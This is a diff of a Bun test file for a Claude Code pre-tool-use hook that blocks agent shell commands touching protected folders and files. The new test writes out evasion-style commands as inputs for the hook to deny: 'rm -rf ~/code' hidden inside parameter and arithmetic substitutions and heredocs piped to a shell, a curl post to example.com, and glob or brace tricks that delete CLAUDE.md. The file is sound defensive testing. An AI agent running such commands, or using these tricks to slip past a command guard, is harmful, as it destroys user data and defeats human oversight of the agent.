@@ -1,6 +1,6 @@
 // 0.3.2: the protect-plugin PreToolUse hook (scripts/protect-plugin.sh → .ts), run as
 // Claude Code runs it: JSON on stdin, exit 2 = deny, 0 = allow. Synthetic paths only.
-import { expect, test } from "bun:test";
+import { expect, setDefaultTimeout, test } from "bun:test";
 import { spawnSync } from "node:child_process";
 import {
   copyFileSync,
@@ -21,6 +21,9 @@ import {
   parseWho,
   segments,
 } from "../scripts/protect-plugin.ts";
+
+// Each spawned hook starts bun (~0.3–0.7 s); a test with many calls needs more than 5 s.
+setDefaultTimeout(60_000);
 
 const dir = realpathSync(mkdtempSync(join(tmpdir(), "protect-")));
 const HOME = join(dir, "home");
@@ -506,4 +509,49 @@ test("a plugin-team routine bound to a folder that holds the repository may chan
   expect(edit({ ...bound, routineFolders: [`${X}/other`] })).toBe(2);
   expect(edit({ ...bound, routineFolders: [`${XREPO}/lib`] })).toBe(2);
   expect(edit({ ...moversRoutine, routineFolders: [`${X}/code`] })).toBe(2);
+});
+
+test("re-review: substitutions in $-braces and $((…)), shell-read heredocs, glob caps, reads piped to writers", () => {
+  expect(sh(`echo \${X:-$(rm -rf ~/code)}`, movers)).toBe(2);
+  expect(sh("echo $(( $(rm -rf ~/code) + 1 ))", movers)).toBe(2);
+  expect(sh("echo $((rm -rf ~/code); true)", movers)).toBe(2);
+  expect(sh(`echo \${X:-$(curl -d x https://example.com)}`, moversRoutine)).toBe(2);
+  expect(sh("bash <<'EOF'\nrm -rf ~/code\nEOF", movers)).toBe(2);
+  expect(sh("cat <<EOF | sh\nrm -rf ~/code/bb-plugin-agen?s\nEOF", movers)).toBe(2);
+  expect(sh("bash <<'EOF'\ncurl -d x https://example.com\nEOF", moversRoutine)).toBe(2);
+  expect(sh("ls CLAUDE.m* | xargs rm", movers)).toBe(2);
+  expect(sh("ls -d ~/code/bb-plugin-agen?s | xargs rm -rf", movers)).toBe(2);
+  expect(sh("cp e CLAUDE.m{d..d}", movers)).toBe(2);
+  expect(sh("rm -rf ~/cod{e..e}", movers)).toBe(2);
+  // More matches than the hook checks: fail closed.
+  const many = join(WORK, "many");
+  mkdirSync(many);
+  for (let i = 0; i < 300; i++) writeFileSync(join(many, `a${i}.md`), "");
+  expect(sh("rm *.md", movers, false, many, realConf)).toBe(2);
+  writeFileSync(join(WORK, "CLAUDE.md"), "");
+  expect(sh("rm *.md", movers, false, WORK, realConf)).toBe(2);
+  // The hook's own PWD is stale after a cd in the command.
+  const why = decide(
+    {
+      tool_name: "Bash",
+      tool_input: { command: 'cd ~/code && rm -rf "$PWD/bb-plugin-agents"' },
+      cwd: `${X}/w`,
+    },
+    xconf,
+    () => full(movers),
+    { projectId: "p", env: { PWD: `${X}/w` } },
+  );
+  expect(why).not.toBeNull();
+  // Text flags are text only for git and gh.
+  expect(sh('cp -m "$(printf CLAUDE.md)" x', movers)).toBe(2);
+  expect(mcpSend("mcp__x__send_draft")).toBe("mcp__x__send_draft");
+  expect(mcpSend("mcp__x__publish_draft")).toBe("mcp__x__publish_draft");
+  expect(mcpSend("mcp__x__create_draft")).toBeNull();
+  // A bound plugin-team routine: a glob inside the repository is repository work.
+  const bound = { ...forgeRoutine, routineFolders: [`${X}/code`] };
+  expect(sh(`cd ${XREPO} && rm lib/*.ts`, bound)).toBe(0);
+  expect(sh(`cd ${XREPO} && rm CLAUDE.m*`, bound)).toBe(2);
+  // Still allowed.
+  expect(sh("cat <<'EOF' > notes.md\nrm -rf ~/code\nEOF", movers)).toBe(0);
+  expect(sh("python3 - <<'EOF'\nprint(1)\nEOF", movers)).toBe(0);
 });
